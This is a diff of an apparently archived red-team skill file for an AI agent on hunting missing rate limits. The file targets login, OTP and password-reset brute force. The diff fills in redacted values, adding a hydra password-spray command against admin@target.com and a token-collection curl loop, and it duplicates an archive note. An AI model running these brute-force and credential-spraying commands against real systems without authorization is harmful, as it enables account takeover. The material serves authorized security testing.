@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/hunt-brute-force/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/hunt-brute-force/SKILL.md on 2026-10-21 -->
+
 ---
 name: hunt-brute-force
 description: "Hunt Missing/Weak Rate Limiting — login brute force, OTP/2FA brute force (10^6 keyspace), password-reset-token brute, credential stuffing, username/email enumeration via error-string / status-code / timing differences, weak password policy, missing CAPTCHA, IP-based rate-limit bypass via X-Forwarded-For and friends, ReDoS. Distinguishes hard lockout vs soft IP-throttle vs CAPTCHA-injection vs silent shadow-throttling (avoids false-negative 'no rate limit' conclusions). Medium to Critical depending on what the brute reaches (OTP→ATO = Critical)."
@@ -9,6 +11,9 @@ license: MIT
 category: redteam
 tags: [brute-force, hunt, redteam]
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/hunt-brute-force`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-brute-force/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/hunt-brute-force`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-brute-force/…')`，不要相对 `references/legacy/` 解析。
 
@@ -172,7 +177,7 @@ done
 ```bash
 # Collect reset/session/OTP tokens for YOUR OWN test account, then quantify entropy.
 for i in $(seq 1 20); do
-  curl --max-time 30 --connect-timeout 10 -s -X POST "https://$TARGET/forgot-password" -d "email=<EMAIL-REDACTED>"
+  curl --max-time 30 --connect-timeout 10 -s -X POST "https://$TARGET/forgot-password" -d "email=your-test@email.com"
   # Extract token from the email/link and append to tokens.txt
   sleep 2
 done
@@ -228,8 +233,8 @@ ffuf -u "https://$TARGET/api/verify-otp" -X POST \
 # Add -p 0.1 jitter and watch the Errors/RateLimited counters; stop if the success oracle stops firing.
 
 # ---- hydra: login spray ----
-hydra -l <EMAIL-REDACTED> -P ~/wordlists/top-1000.txt "$TARGET" \
-  http-post-form "/api/login:email=^USER^&password=<REDACTED>" -t 4
+hydra -l admin@target.com -P ~/wordlists/top-1000.txt "$TARGET" \
+  http-post-form "/api/login:email=^USER^&password=^PASS^:Invalid" -t 4
 
 # ---- nuclei: rate-limit / default-cred templates ----
 nuclei -u "https://$TARGET" -t http/fuzzing/ -t http/default-logins/ -severity medium,high,critical
